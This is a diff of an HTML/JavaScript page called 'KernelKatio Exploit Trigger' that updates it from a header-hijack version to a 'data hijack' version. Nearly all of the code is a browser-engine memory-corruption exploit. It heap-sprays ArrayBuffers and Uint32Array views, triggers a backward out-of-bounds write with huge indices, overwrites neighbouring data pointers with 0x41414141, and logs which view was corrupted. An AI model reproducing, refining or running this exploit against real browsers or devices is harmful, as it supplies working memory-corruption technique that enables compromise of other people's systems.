@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio Exploit Trigger v10.0 (Header Hijack)</title>
+    <title>KernelKatio Exploit Trigger v11.0 (Data Hijack)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -14,7 +14,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v10.0</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v11.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
     <div id="credits">❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️</div>
@@ -40,45 +40,44 @@
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- HEADER HIJACK v10.0 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- DATA HIJACK v11.0 (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                // 1. Wir erstellen Opfer-Arrays und speichern sie
-                let victims = [];
-                for (let i = 0; i < 3000; i++) {
-                    // Wir nehmen Float64Array, um die Header-Größe zu standardisieren
-                    victims.push(new Float64Array(16)); 
+                // 1. Spray: ArrayBuffers und Views
+                let buffers = [];
+                let views = [];
+                for (let i = 0; i < 2000; i++) {
+                    let buf = new ArrayBuffer(TARGET_SIZE);
+                    buffers.push(buf);
+                    views.push(new Uint32Array(buf));
                 }
-                uiLog(`Phase 1: Sprayed 3000 Float64Arrays.`);
+                uiLog(`Phase 1: Sprayed 2000 ArrayBuffers + Views.`);
 
                 // 2. Der verwundbare Buffer
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 2: Triggering backward overflow to hit headers...");
+                uiLog("Phase 2: Triggering backward overflow to corrupt data pointers...");
 
                 let corrupted = false;
 
-                // 3. Overflow: Wir schreiben ein riesiges Muster rückwärts (256 KB)
+                // 3. Overflow: Wir schreiben 0x41414141 rückwärts
                 for (let offset = 1; offset <= 65536; offset++) {
                     let hugeIndex = 0xFFFFFFFF - (offset - 1);
                     
                     try {
-                        // Wir schreiben 0xFFFFFFFF (wird als Länge interpretiert)
-                        vulnView32[hugeIndex] = 0xFFFFFFFF; 
+                        vulnView32[hugeIndex] = 0x41414141; 
                     } catch (e) {
                         break; 
                     }
 
-                    // 4. Check: Hat eines der 3000 Opfer-Arrays seine Länge geändert?
-                    // Wir prüfen nur alle 100 Schritte, um die Loop nicht zu verlangsamen
+                    // 4. Check: Hat einer der Views plötzlich 0x41414141 an Offset 0?
+                    // Wenn ja, haben wir den m_vector Pointer korrumpiert!
                     if (offset % 100 === 0) {
-                        for (let i = 0; i < victims.length; i++) {
-                            let len = victims[i].length;
-                            
-                            if (len !== 16) {
-                                uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
-                                uiLog(`Hit at -${offset * 4} bytes. Array ${i} length is now: ${len}`, true);
+                        for (let i = 0; i < views.length; i++) {
+                            if (views[i][0] === 0x41414141) {
+                                uiLog(`!!! [DATA POINTER CORRUPTED] !!!`, true);
+                                uiLog(`Hit at -${offset * 4} bytes. View ${i} is now pointing to 0x41414141!`, true);
                                 corrupted = true;
                                 break;
                             }
